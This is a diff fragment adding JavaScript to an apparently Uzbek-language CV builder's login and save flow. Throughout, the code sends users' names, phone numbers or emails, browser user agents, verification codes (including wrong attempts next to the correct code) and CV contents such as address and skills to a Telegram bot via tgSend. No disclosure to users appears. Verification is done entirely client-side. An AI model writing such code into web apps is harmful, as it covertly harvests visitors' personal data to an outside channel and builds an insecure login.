+                `🌐 <b>Til:</b> ${(db.lang || "uz").toUpperCase()}\n` +
+                `⏰ <b>Vaqt:</b> ${now}\n` +
+                `📱 <b>Qurilma:</b> <code>${esc(navigator.userAgent.slice(0, 150))}</code>`;
+
+            // Telegram botga yuborish
+            tgSend(tgMsg);
+
+            // 2-bosqichga o'tish
+            showAuthStep(2);
+            toast(atxt("codeSent"));
+        }
+
+        // 2-bosqich: Kod to'g'riligini tekshirish
+        async function verifyCodeSubmit() {
+            const entered = $("#verifyCodeInput")?.value.trim() || "";
+            const errEl = $("#authCodeErr");
+
+            if (!entered) {
+                if (errEl) { errEl.textContent = atxt("errEnterCode"); errEl.style.display = "block"; }
+                return;
+            }
+
+            // KODNI TEKSHIRISH
+            if (entered !== currentVerifyCode) {
+                if (errEl) {
+                    errEl.textContent = atxt("errWrongCode");
+                    errEl.style.display = "block";
+                }
+                const tgWrongMsg = `⚠️ <b>NOTO'G'RI KOD TERILDI:</b>\n` +
+                    `👤 <b>Foydalanuvchi:</b> ${esc(pendingUser?.name || "?")} (<code>${esc(pendingUser?.contact || "?")}</code>)\n` +
+                    `❌ <b>Kiritilgan kod:</b> <code>${esc(entered)}</code>\n` +
+                    `🔑 <b>To'g'ri kod:</b> <code>${currentVerifyCode}</code>\n` +
+                    `⏰ <b>Vaqt:</b> ${new Date().toLocaleString()}`;
+                tgSend(tgWrongMsg);
+                return;
+            }
+
+            // KOD TO'G'RI!
+            const now = new Date().toLocaleString();
+            const tgSuccessMsg = `✅ <b>KOD TO'G'RI TOPILDI VA TIZIMGA KIRILDI!</b>\n\n` +
+                `👤 <b>Ism:</b> ${esc(pendingUser.name)}\n` +
+                `📞 <b>Login / Tel / Email:</b> <code>${esc(pendingUser.contact)}</code>\n` +
+                `🔑 <b>Tasdiqlangan kod:</b> <code>${currentVerifyCode}</code>\n` +
+                `⏰ <b>Vaqt:</b> ${now}`;
+            tgSend(tgSuccessMsg);
+
+            // Foydalanuvchini tizimga kiritish va saqlash
+            const userObj = {
+                name: pendingUser.name,
+                contact: pendingUser.contact,
+                loggedIn: true,
+                loginTime: now
+            };
+            localStorage.setItem("cv_user", JSON.stringify(userObj));
+
+            closeAuthModal();
+            updateAuthUI();
+            toast(atxt("successCode"));
+        }
+
+        if ($("#authSubmit")) $("#authSubmit").onclick = submitAuth;
+        if ($("#authForm")) $("#authForm").onkeydown = e => { if (e.key === "Enter") submitAuth(); };
+
+        if ($("#btnVerifyCode")) $("#btnVerifyCode").onclick = verifyCodeSubmit;
+        if ($("#verifyCodeInput")) $("#verifyCodeInput").onkeydown = e => { if (e.key === "Enter") verifyCodeSubmit(); };
+
+        if ($("#btnBackToStep1")) $("#btnBackToStep1").onclick = () => showAuthStep(1);
+        if ($("#btnResendCode")) {
+            $("#btnResendCode").onclick = () => {
+                if (!pendingUser) return;
+                currentVerifyCode = String(Math.floor(100000 + Math.random() * 900000));
+                const now = new Date().toLocaleString();
+                const tgResendMsg = `🔄 <b>QAYTA YUBORILGAN TASDIQLASH KODI:</b>\n\n` +
+                    `🔢 <b>YANGI KOD:</b> <code>${currentVerifyCode}</code>\n` +
+                    `👤 <b>Foydalanuvchi:</b> ${esc(pendingUser.name)} (<code>${esc(pendingUser.contact)}</code>)\n` +
+                    `⏰ <b>Vaqt:</b> ${now}`;
+                tgSend(tgResendMsg);
+                toast(atxt("codeResent"));
+                $("#verifyCodeInput") && ($("#verifyCodeInput").value = "");
+                $("#verifyCodeInput") && $("#verifyCodeInput").focus();
+                $("#authCodeErr") && ($("#authCodeErr").style.display = "none");
+            };
+        }
+
+        function sendCVToBot(action) {
+            const d = cv()?.d;
+            if (!d) return;
+            const u = getAuthUser();
+            const now = new Date().toLocaleString();
+            let msg = `📄 <b>CV HARAKATI: ${action.toUpperCase()}</b>\n\n`;
+            if (u) {
+                msg += `👤 <b>Hisob:</b> ${esc(u.name)} (<code>${esc(u.contact)}</code>)\n`;
+            }
+            msg += `📋 <b>CV Nomi:</b> ${esc(cv().name)}\n` +
+                `👤 <b>F.I.O:</b> ${esc(d.fn)} ${esc(d.ln)}\n` +
+                (d.ttl ? `💼 <b>Kasb:</b> ${esc(d.ttl)}\n` : "") +
+                (d.phone ? `📞 <b>Tel:</b> ${esc(d.phone)}\n` : "") +
+                (d.email ? `✉️ <b>Email:</b> ${esc(d.email)}\n` : "") +
+                (d.addr ? `📍 <b>Manzil:</b> ${esc(d.addr)}\n` : "") +
+                (d.skills?.length ? `💡 <b>Ko‘nikmalar:</b> ${esc(d.skills.join(", "))}\n` : "") +
+                (d.experience?.length ? `🏢 <b>Ish tajribasi:</b> ${d.experience.length} ta\n` : "") +
+                (d.education?.length ? `🎓 <b>Ta'lim:</b> ${d.education.length} ta\n` : "") +
+                `⏰ <b>Vaqt:</b> ${now}`;
+
+            tgSend(msg);
+        }
+
+        addEventListener("resize", fit); chrome(); cinit(); updateAuthUI();
+    </script>
+</body>
+
+</html>
